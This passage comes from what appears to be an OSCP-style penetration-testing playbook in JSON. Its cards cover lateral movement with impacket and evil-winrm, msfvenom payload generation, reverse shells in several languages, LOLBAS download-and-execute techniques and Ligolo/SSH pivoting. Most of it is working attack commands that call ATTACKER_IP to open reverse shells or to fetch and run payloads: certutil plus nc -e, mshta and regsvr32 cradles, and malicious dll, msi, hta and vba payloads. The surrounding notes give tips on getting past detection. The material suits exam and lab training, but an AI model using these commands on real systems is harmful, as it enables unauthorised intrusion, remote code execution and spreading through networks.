+  "expected": "nxc prints SMB host details then either [+] domain\\user:password or [+] ... (Pwn3d!). evil-winrm gives an *Evil-WinRM* PS prompt. impacket-psexec prints its service upload and start lines and lands on a C:\\Windows\\system32> prompt where whoami says nt authority\\system. wmiexec gives a C:\\> prompt running as the user.",
+  "interpretation": "Run the nxc check first and read it precisely, because the three outcomes mean three different next steps. (Pwn3d!) means administrative access, so the impacket tools will work. A bare [+] means the credential is correct but has no administrative rights on this host — that is a real result, not a failure, and the next move is WinRM or RDP, or this host is simply not where this credential is useful. STATUS_LOGON_FAILURE means the credential itself is wrong here; STATUS_ACCESS_DENIED means it is right and the rights are missing, and conflating the two sends people back to re-verifying a credential that was fine. Match the tool to the port rather than trying all of them: 5985 means evil-winrm, 445 plus admin means psexec or wmiexec, 3389 means xfreerdp. Remember which identity you end up as — psexec gives SYSTEM, wmiexec runs as the user — because that changes what you can read next. For a local account the domain part has to change too: ./user for impacket, --local-auth for nxc, or everything fails in a way that looks like a bad password.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Shell obtained — record the tool, the port and whether you are SYSTEM or the user"
+   },
+   {
+    "set": "done_none",
+    "when": "Credential verified valid but no shell route exists (not admin, not in Remote Management or Remote Desktop Users) — the check is COMPLETE, use the credential elsewhere"
+   },
+   {
+    "set": "review",
+    "when": "Access denied on every route despite a valid credential — recheck local versus domain auth and the hash format before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "445, 5985 and 3389 are all closed or filtered, or the credential is rejected outright — nothing to decide here yet"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-wmiexec domain.local/user:password@$IP",
+    "explanation": "Semi-interactive shell over WMI. Also needs admin, but drops no service — quieter than psexec. Runs as the user rather than SYSTEM"
+   },
+   {
+    "cmd": "impacket-smbexec domain.local/user:password@$IP",
+    "explanation": "Shell over SMB without dropping a binary — the fallback when psexec and wmiexec are both caught"
+   },
+   {
+    "cmd": "xfreerdp /v:$IP /u:user /p:'password' /dynamic-resolution /drive:evil,$HOME/evil",
+    "explanation": "RDP session on 3389. Needs the user in Remote Desktop Users. /drive shares your ~/evil directory into the session, which is the easiest way to get tools across. For a hash, /pth instead of /p, which needs Restricted Admin",
+    "note": "A GUI session, so it is slow over a tunnel, and it logs the user in interactively."
+   }
+  ]
+ },
+ {
+  "id": "v3-shell-0",
+  "phase": "Reference: Shells & Payloads",
+  "title": "msfvenom payload generation reference",
+  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc.",
+  "commands": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
+    "explanation": "Generated on Kali, run on a 64-bit Windows target. Stageless, so a plain nc listener catches it"
+   },
+   {
+    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
+    "explanation": "Generated on Kali, run on a Linux target. Stageless ELF — chmod +x it first"
+   },
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "Runs on KALI. Catches any stageless payload, and does not count as a Metasploit use"
+   }
+  ],
+  "links": [
+   {
+    "label": "msfvenom cheatsheet (HackingArticles)",
+    "url": "https://www.hackingarticles.in/msfvenom-cheatsheet-windows-exploitation/"
+   },
+   {
+    "label": "PayloadsAllTheThings — Reverse Shell",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   }
+  ],
+  "guides": [
+   {
+    "title": "msfvenom is UNRESTRICTED on OSCP",
+    "text": "msfvenom (payload generator) is fully allowed — use it as many times as you want on every machine. The restriction is msfconsole (multi/handler, Meterpreter, exploit modules). To avoid burning your one Metasploit use: generate stageless payloads (shell_reverse_tcp with underscore) and catch them with nc -lvnp. Staged payloads (shell/reverse_tcp with slash) REQUIRE multi/handler."
+   },
+   {
+    "title": "Staged vs Stageless",
+    "text": "Staged (/) — small stub downloads full payload from handler. REQUIRES multi/handler (counts as Metasploit). Example: windows/x64/shell/reverse_tcp. Stageless (_) — entire payload in one binary. Works with plain nc listener. Example: windows/x64/shell_reverse_tcp. ALWAYS prefer stageless for OSCP unless you deliberately want to use your Metasploit attempt."
+   },
+   {
+    "title": "Common bad characters for BOF",
+    "text": "\\x00 (null) — almost always bad. \\x0a (newline) and \\x0d (carriage return) — bad in string-based overflows. Use -b '\\x00\\x0a\\x0d' to exclude them. For specific apps, test with pattern_create + pattern_offset first, then identify bad chars by sending all bytes and checking which get mangled."
+   },
+   {
+    "title": "Quick payload selection",
+    "text": "File upload on web server → aspx (IIS), war (Tomcat), php (Apache/Nginx). DLL hijacking → dll format. AlwaysInstallElevated → msi format. Client-side phishing → hta-psh or vba-psh. BOF exploit dev → python or c format with -b for bad chars. Direct execution → exe (Windows) or elf (Linux)."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Generate the right payload for how you can deliver it, in a form a plain netcat listener can catch.",
+  "env": "kali",
+  "interpretation": "Two things decide the command: how you can deliver the payload, and what will catch it. Pick the format from the delivery path — exe or elf for direct execution, aspx or war or php for a file upload, dll for a hijack, msi for AlwaysInstallElevated, python or c for exploit development — and pick stageless (the underscore form, shell_reverse_tcp) so that nc catches it and you keep your single Metasploit use for something that needs it. Staged payloads (the slash form) require multi/handler and will connect and then hang against a plain listener, which looks exactly like a broken payload. The error that costs the most time is LHOST: it must be your VPN address, not your LAN address, and msfvenom will happily build a payload that calls back to an unreachable IP. Architecture matters next — a 64-bit payload will not run in a 32-bit process, so when in doubt build both. Finally, a stock msfvenom EXE on disk is among the most reliably detected files you can write to a Windows host, so if execution dies instantly with no callback, assume the file was removed rather than that the command was wrong, and change technique rather than re-encoding the same payload.",
+  "alternatives": [
+   {
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev32.exe",
+    "explanation": "32-bit Windows stageless — use it when the target is x86 or you cannot tell"
+   },
+   {
+    "cmd": "msfvenom -p php/reverse_php LHOST=ATTACKER_IP LPORT=443 -o shell.php",
+    "explanation": "PHP reverse shell for a web upload. Strip the leading <?php if you are pasting into an existing PHP file"
+   },
+   {
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o shell.war",
+    "explanation": "WAR for a Tomcat manager upload, deployed through /manager/text/deploy",
+    "note": "Needs Tomcat manager credentials and the deploy endpoint reachable."
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f aspx -o shell.aspx",
+    "explanation": "ASPX payload for an IIS upload"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f dll -o evil.dll",
+    "explanation": "DLL, for DLL hijacking, service binary replacement or rundll32"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f msi -o evil.msi",
+    "explanation": "MSI, for AlwaysInstallElevated: msiexec /quiet /qn /i evil.msi"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f python -v shellcode",
+    "explanation": "Windows shellcode as a Python variable, for exploit scripts and buffer overflows"
+   },
+   {
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f c -b '\\x00\\x0a\\x0d'",
+    "explanation": "C shellcode with bad characters excluded — null, newline and carriage return"
+   },
+   {
+    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f python -v buf",
+    "explanation": "Linux 64-bit shellcode as a Python variable, for BOF work"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
+    "explanation": "HTA payload that launches PowerShell, for client-side delivery",
+    "note": "Client-side delivery, so it needs a user to open it. Worth knowing where it fits, rarely the path on a standard machine."
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f vba-psh",
+    "explanation": "VBA macro body to paste into an Office document's macro editor",
+    "note": "Same: needs a user to enable macros."
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -e x64/xor_dynamic -i 3 -o encoded.exe",
+    "explanation": "Encoded EXE. The encoder changes the bytes; it does not change what the payload does",
+    "note": "Encoders were designed to avoid bad characters, not to defeat antivirus. Public encoder output is itself well known to current defences, so do not plan around it."
+   },
+   {
+    "cmd": "rlwrap nc -lvnp 443",
+    "explanation": "Runs on KALI. Same listener with history and arrow keys — noticeably better for a Windows shell"
+   },
+   {
+    "cmd": "msfvenom -l payloads | grep shell_reverse_tcp",
+    "explanation": "List the stageless reverse shell payloads, to get the platform and architecture string right"
+   },
+   {
+    "cmd": "msfvenom -l formats",
+    "explanation": "List the output formats"
+   },
+   {
+    "cmd": "msfvenom -l encoders",
+    "explanation": "List the encoders"
+   }
+  ]
+ },
+ {
+  "id": "v3-shell-1",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Alternative language reverse shells",
+  "description": "When bash, python, and PHP aren't available, use Perl, Ruby, Node.js, or Lua. At least one of these is usually installed.",
+  "commands": [
+   {
+    "cmd": "perl -e 'use Socket;$i=\"ATTACKER_IP\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+    "explanation": "Perl. Present on almost every Linux system, including minimal and older ones, and the first thing to try after bash and python"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "revshells.com",
+    "url": "https://github.com/0dayCTF/reverse-shell-generator"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Cheat Sheet (payloads)",
+    "url": "https://medium.com/@cymtrick/oscp-cheat-sheet-5b8aeae085ad"
+   },
+   {
+    "label": "Upgrading Reverse Shells",
+    "url": "https://jonathanh.co.uk/blog/upgrading-reverse-shells"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get a callback off a Linux target that has none of the usual interpreters installed.",
+  "env": "linux",
+  "expected": "Your Kali listener prints a connection from the target. These shells typically arrive with no prompt at all — type id or whoami to confirm you have one rather than assuming it failed.",
+  "interpretation": "This card is the answer to \"nothing I tried is installed\", so the first step is to find out what is actually there before pasting one-liners; the interpreter that exists on the box is usually tied to what the box does, and a web application's language is the best guess. All four still need a listener up on Kali first, and all four inherit the same quoting hazard as any one-liner — the nested quotes here are heavier than most, so deliver them through a file if your execution primitive mangles them. None of these gives you a TTY, so upgrade the shell as soon as it lands.",
+  "alternatives": [
+   {
+    "cmd": "ruby -rsocket -e'f=TCPSocket.open(\"ATTACKER_IP\",443).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+    "explanation": "Ruby, on a box that hosts a Ruby application",
+    "note": "Usually only present where a Ruby application is deployed."
+   },
+   {
+    "cmd": "node -e '(function(){var net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]);var client=new net.Socket();client.connect(443,\"ATTACKER_IP\",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});})()'",
+    "explanation": "Node.js, which turns up on modern JavaScript application servers"
+   },
+   {
+    "cmd": "lua -e \"require('socket');require('os');t=socket.tcp();t:connect('ATTACKER_IP','443');os.execute('/bin/sh -i <&3 >&3 2>&3');\"",
+    "explanation": "Lua, uncommon as a general interpreter",
+    "note": "Needs the luasocket module, which is often not installed even where the lua binary is."
+   }
+  ]
+ },
+ {
+  "id": "v3-shell-2",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Windows reverse shells without PowerShell",
+  "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
+  "commands": [
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/nc64.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "explanation": "Download a netcat build with certutil and run it. The simplest Windows callback, and the one most likely to be caught on disk"
+   },
+   {
+    "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
+    "explanation": "Run a payload already on disk without a console window appearing"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "nc.exe binaries",
+    "url": "https://github.com/int0x33/nc.exe"
+   },
+   {
+    "label": "powercat",
+    "url": "https://github.com/besimorhino/powercat"
+   },
+   {
+    "label": "Nishang",
+    "url": "https://github.com/samratashok/nishang"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Cheat Sheet (payloads)",
+    "url": "https://medium.com/@cymtrick/oscp-cheat-sheet-5b8aeae085ad"
+   },
+   {
+    "label": "Upgrading Remote Shells (Windows)",
+    "url": "https://zweilosec.github.io/posts/upgrade-windows-shell"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get a callback off a Windows host when PowerShell is blocked, logged or constrained.",
+  "env": "windows",
+  "expected": "A successful certutil run prints CertUtil: -URLCache command completed successfully, and the file exists at the path you gave. Your listener then shows the connection. A blocked download prints an error or writes nothing, and a deleted payload gives you a successful download followed by no callback at all.",
+  "interpretation": "These are LOLBAS techniques, and their value is that the binaries are already present and often permitted, not that they are undetected — on a fully patched host with Defender enabled, several of them are flagged by name and behaviour. Expect the honest outcome on a lab or older machine and treat them as lab and legacy techniques rather than reliable evasion. The specific traps: -e cmd.exe only exists in some netcat builds, so a plain nc that rejects it needs a different approach; mshta and regsvr32 both require you to host the payload file and both have fiddly quoting that fails silently; and the download step succeeding tells you nothing about whether the payload survived on disk. A successful download followed by no callback almost always means the file was removed, not that the shell command was wrong. Write to a directory you know is writable (C:\\Windows\\Temp is the usual choice) and keep in mind that a hidden launcher only hides the window, not the process.",
+  "alternatives": [
+   {
+    "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP/rev.ps1)\"\", 0:close\")",
+    "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
+    "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required."
+   },
+   {
+    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP/shell.sct scrobj.dll",
+    "explanation": "regsvr32 fetching and running a remote scriptlet",
+    "note": "Needs the .sct hosted on your server and reachable from the target."
+   },
+   {
+    "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs && cscript C:\\Windows\\Temp\\run.vbs",
+    "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution"
+   }
+  ]
+ },
+ {
+  "id": "v3-pivot-0",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Ligolo-ng — the pivot to reach for first",
+  "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (2+ NICs — one on your subnet, one on an internal subnet). IMPORTANT: Not every compromised host is dual-homed. Run ipconfig and route print FIRST. If the box only has 1 NIC on your subnet, it cannot pivot — find another host.",
+  "commands": [
+   {
+    "cmd": "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+    "explanation": "[KALI] Start the proxy and wait for agent callbacks. Once the tun interface is owned by your user, the proxy itself does not need sudo — the ip route command does"
+   },
+   {
+    "cmd": "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "explanation": "[CLIP→WIN] Right-click paste into the RDP cmd window. Runs the agent and connects it back to your proxy"
+   },
+   {
+    "cmd": "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 172.16.0.0/24",
+    "explanation": "[KALI] Route the INTERNAL subnet down the tunnel. 172.16.0.0/24 is a placeholder — replace it with the second NIC's subnet as ligolo's own ifconfig reported it"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
+    "explanation": "[KALI] The verification step. If internal hosts answer here, the tunnel genuinely carries traffic"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Tunnel & Pivot with Ligolo-ng",
+    "url": "https://software-sinner.medium.com/how-to-tunnel-and-pivot-networks-using-ligolo-ng-cf828e59e740"
+   },
+   {
+    "label": "How to do Pivoting and Tunneling",
+    "url": "https://medium.com/@zoroya007/how-to-do-pivoting-and-tunneling-09111b2fac2c"
+   },
+   {
+    "label": "Port Forwarding & Tunnelling Cheatsheet",
+    "url": "https://www.hackingarticles.in/port-forwarding-tunnelling-cheatsheet/"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   },
+   {
+    "label": "Ligolo-ng releases",
+    "url": "https://github.com/nicocha30/ligolo-ng/releases"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this host can pivot at all, and then prove that the route you added actually carries traffic to the internal subnet.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Shell or command execution on the candidate pivot host",
+    "need": "shell"
+   },
+   {
+    "text": "The host is dual-homed — confirmed with ipconfig /all or ip a before anything else"
+   },
+   {
+    "text": "The agent binary can reach your Kali on 11601 outbound"
+   }
+  ],
+  "expected": "The proxy prints an \"Agent joined\" line with the agent's name and hostname when the callback lands. In the proxy console, ifconfig lists the agent host's interfaces including the internal one, and start reports the tunnel is up. After the ip route add, the nmap verification returns normal open/closed results with syn-ack reasons for internal addresses; before it, every internal host looks unreachable.",
+  "interpretation": "The order is: create the tun once, start the proxy, get the agent running on the pivot, then in the proxy console session, ifconfig, start, and only then add the route on Kali and verify with nmap. The first question is the one people skip: if ipconfig or ip a shows a single NIC on your own subnet, this host cannot pivot and no amount of tunnel configuration will change that — go and find a dual-homed host. Note that 172.16.0.0/24 and every internal address on this card are literal placeholders standing in for the subnet ligolo's ifconfig showed you; they are not tokens the app substitutes, and routing the example subnet instead of the real one is the most common reason the verification scan comes back empty. When nothing is reachable, check in this order: does the route exist, was start actually run for this session, and is the routed subnet the right one. Also remember the asymmetry — you can reach in, but internal hosts have no route back to your Kali, so any reverse shell from the far side needs a ligolo listener first. Scan the far side with -sT -Pn and a short port list; a full-range scan through a tunnel is slow enough to eat an hour.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Internal hosts answer through the tunnel — record them and continue enumeration through the route"
+   },
+   {
+    "set": "done_none",
+    "when": "Tunnel verified up and the internal subnet really has no other live hosts on the scanned ports — the check is COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "Agent joined but nothing routes — recheck start, the route, and that the subnet matches ligolo's ifconfig before giving up"
+   },
+   {
+    "set": "blocked",
+    "when": "Host has a single NIC, or the agent cannot call back on 11601 — this host is not a pivot, find another"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "clip ipconfig /all",
+    "explanation": "[CLIP→WIN] FIRST: does this host have two or more NICs? Only a dual-homed box can pivot"
+   },
+   {
+    "cmd": "clip route print",
+    "explanation": "[CLIP→WIN] Non-default routes point at the internal subnets worth reaching"
+   },
+   {
+    "cmd": "clip arp -a",
+    "explanation": "[CLIP→WIN] ARP cache — hosts the pivot has already talked to"
+   },
+   {
+    "cmd": "ip a",
+    "explanation": "[LINUX TARGET] Same question on Linux: is there a second interface?"
+   },
+   {
+    "cmd": "ip route",
+    "explanation": "[LINUX TARGET] Same question for the routing table"
+   },
+   {
+    "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up",
+    "explanation": "[KALI] One-time setup per boot: create the ligolo tun interface and own it as your user",
+    "note": "Needed once per Kali boot. Skipping it is why the proxy appears to start but no route can be added."
+   },
+   {
+    "cmd": "clip copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "[CLIP→WIN] Copy the agent in from the RDP drive share (Remmina share folder ~/evil)"
+   },
+   {
+    "cmd": "cd /usr/share/windows-resources/binaries && python3 -m http.server 80",
+    "explanation": "[KALI] Serve the agent over HTTP when there is no RDP drive share. This directory holds Kali's bundled Windows binaries, including ligolo-ng_agent_amd64.exe",
+    "note": "Serving on port 80 needs root. Check the exact agent filename in that directory before you type the download URL."
+   },
+   {
+    "cmd": "clip certutil -urlcache -f http://ATTACKER_IP/ligolo-ng_agent_amd64.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "[CLIP→WIN] Pull the agent down over HTTP instead of through the drive share"
+   },
+   {
+    "cmd": "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert &",
+    "explanation": "[LINUX TARGET] Run the agent directly when the foothold is Linux"
+   },
+   {
+    "cmd": "session",
+    "explanation": "[LIGOLO PROXY] In the proxy console once the agent has joined: select the session"
+   },
+   {
+    "cmd": "ifconfig",
+    "explanation": "[LIGOLO PROXY] Then list the agent's interfaces. The SECOND subnet is the one you route"
+   },
+   {
+    "cmd": "start",
+    "explanation": "[LIGOLO PROXY] Then bring the tunnel up. Nothing routes until this has been run for the selected session"
+   },
+   {
+    "cmd": "sudo ip route add 172.16.0.0/24 dev ligolo",
+    "explanation": "[LIGOLO PROXY] Add a listener so internal hosts can reach a port on your Kali — this is how you catch reverse shells from the far side",
+    "note": "Internal hosts have no route to your Kali, so a plain reverse shell from the far side will not come back without this."
+   },
+   {
+    "cmd": "sudo ip route del 172.16.0.0/24 dev ligolo",
+    "explanation": "[KALI] Tear the route down before you move to another segment, so you do not confuse two subnets",
+    "note": "Routing a subnet you are already on — or your own VPN subnet — will break your connectivity. Check the subnet before adding, and remove it when done."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-ad-8",
+    "title": "Pivoting with Ligolo-ng",
+    "why": "the short version, in the AD lateral-movement flow"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3b",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Proxychains configuration",
+  "description": "Proxychains routes tools through SOCKS proxies for pivoting. Essential for running tools against internal networks you've tunneled into.",
+  "commands": [
+   {
+    "cmd": "sudo sed -i 's/^socks4 /#socks4 /' /etc/proxychains4.conf && echo 'socks5 127.0.0.1 1080' | sudo tee -a /etc/proxychains4.conf",
+    "explanation": "Add your SOCKS proxy and comment out Kali's default Tor line. With strict_chain set, that dead socks4 9050 entry makes every proxied command fail"
+   },
+   {
+    "cmd": "proxychains4 nmap -sT -Pn -p 21,22,80,445,3389 172.16.0.10",
+    "explanation": "Scan an internal host through the proxy. -sT and -Pn are mandatory, not optional. 172.16.0.10 is a placeholder for the internal target"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "proxychains-ng",
+    "url": "https://github.com/rofl0r/proxychains-ng"
+   },
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Pivoting OSCP: Chisel & Proxychains",
+    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
+   },
+   {
+    "label": "6 Methods to Set Up a Network Pivot",
+    "url": "https://medium.com/learning-cybersecurity/6-methods-to-setup-a-network-pivot-5a0c73b2ea94"
+   },
+   {
+    "label": "Port Forwarding & Tunnelling Cheatsheet",
+    "url": "https://www.hackingarticles.in/port-forwarding-tunnelling-cheatsheet/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Route a Kali tool through a SOCKS proxy correctly, and know which tools simply cannot go through one.",
+  "env": "kali",
+  "expected": "Each proxied connection prints a proxychains line such as [proxy-chain]  ...  127.0.0.1:1080  ...  172.16.0.10:445  ...  OK, and a refused or dead path prints the same line ending in denied or timeout. Those lines are how you tell a proxy problem from a target problem.",
+  "interpretation": "Two configuration traps account for nearly all of the failures. The first is Kali's shipped socks4 127.0.0.1 9050 line: with strict_chain the chain walks every proxy in order, and that dead Tor port kills everything, which is why the primary command comments it out as well as adding yours. The second is nmap: proxychains can only intercept TCP connect calls, so a SYN scan has nothing to hook and ICMP host discovery cannot traverse the proxy at all — without -sT -Pn nmap reports every internal host as down and you conclude the tunnel is broken when it is not. The same limitation rules out anything UDP-based and anything that pings, which is worth knowing before you waste time on a tool that will never work this way. Treat the internal addresses on this card as placeholders for your actual internal target rather than as tokens the app fills in. Finally, if you have a ligolo tun route available, prefer it: a routed interface needs none of this and does not slow every connection down.",
+  "alternatives": [
+   {
+    "cmd": "tail -5 /etc/proxychains4.conf",
+    "explanation": "Read back the end of the config and confirm there is exactly one live proxy line"
+   },
+   {
+    "cmd": "proxychains4 nxc smb 172.16.0.0/24",
+    "explanation": "Sweep an internal range for SMB through the proxy",
+    "note": "A whole /24 through a single SOCKS proxy takes a long time. Narrow it to hosts you have a reason to believe exist."
+   },
+   {
+    "cmd": "proxychains4 evil-winrm -i 172.16.0.10 -u user -p 'password'",
+    "explanation": "WinRM shell on an internal host through the proxy"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3c",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "SSH reverse tunneling",
+  "description": "SSH -R opens ports on your attacker that forward through the compromised host to internal targets. Useful when you have SSH access on the pivot.",
+  "commands": [
+   {
+    "cmd": "ssh -R 9050 user@ATTACKER_IP",
+    "explanation": "Run this ON THE PIVOT. Remote dynamic forwarding: your Kali gets a SOCKS listener on 9050 whose traffic emerges from the pivot"
+   },
+   {
+    "cmd": "ssh -R 8080:172.16.0.10:80 user@ATTACKER_IP",
+    "explanation": "Run this ON THE PIVOT. A single port: your Kali's 8080 reaches 172.16.0.10:80, where that address is a placeholder for the internal target"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "sshuttle",
+    "url": "https://github.com/sshuttle/sshuttle"
+   },
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   }
+  ],
+  "guides": [
+   {
+    "label": "6 Methods to Set Up a Network Pivot",
+    "url": "https://medium.com/learning-cybersecurity/6-methods-to-setup-a-network-pivot-5a0c73b2ea94"
+   },
+   {
+    "label": "Comprehensive Guide on SSH Tunneling",
+    "url": "https://www.hackingarticles.in/comprehensive-guide-on-ssh-tunneling/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Reach an internal service by forwarding it back to your Kali from a Linux pivot you have SSH on.",
+  "env": "linux",
+  "expected": "A working tunnel gives you a listening port on your own Kali — netstat or ss shows it bound on 127.0.0.1 — and connecting to it reaches the internal service. A refused forward prints a warning about the remote port forwarding failing, usually because the port is already in use on your side.",
+  "interpretation": "The direction is the thing to get straight: the command runs on the compromised pivot and connects outbound to your Kali, which means your Kali needs a running sshd and an account the pivot can log into — this is not SSH into the target. The internal addresses are placeholders for whatever the pivot can reach that you cannot. Forwarded ports bind to 127.0.0.1 on your side unless GatewayPorts is enabled, which is fine because you are the one using them. A remote dynamic SOCKS is the flexible option but needs a recent OpenSSH client on the pivot; a plain -R port forward works on anything and is the better choice when you only need one or two services. The usual reason a forward silently does nothing is a stale tunnel still holding the port from an earlier attempt, so check what is listening before you change the command.",
+  "alternatives": [
+   {
+    "cmd": "ssh -R 445:172.16.0.10:445 -R 5985:172.16.0.10:5985 user@ATTACKER_IP",
+    "explanation": "Several forwards in one connection — one -R per internal port you need"
+   },
+   {
+    "cmd": "ssh -N -f -R 9050 user@ATTACKER_IP",
+    "explanation": "Same tunnel with no shell and backgrounded, once you know it works",
+    "note": "Backgrounding hides the errors. Run it in the foreground once first, confirm the forward, then background it."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3d",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Double pivoting (multi-hop)",
+  "description": "When the target network has multiple segments, chain tunnels to reach deeper networks. Ligolo and SSH both support multi-hop.",
+  "commands": [
+   {
+    "cmd": "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert",
+    "explanation": "Runs on the FIRST pivot. The agent connects out to your proxy on Kali as normal"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:11602 --to 127.0.0.1:11601",
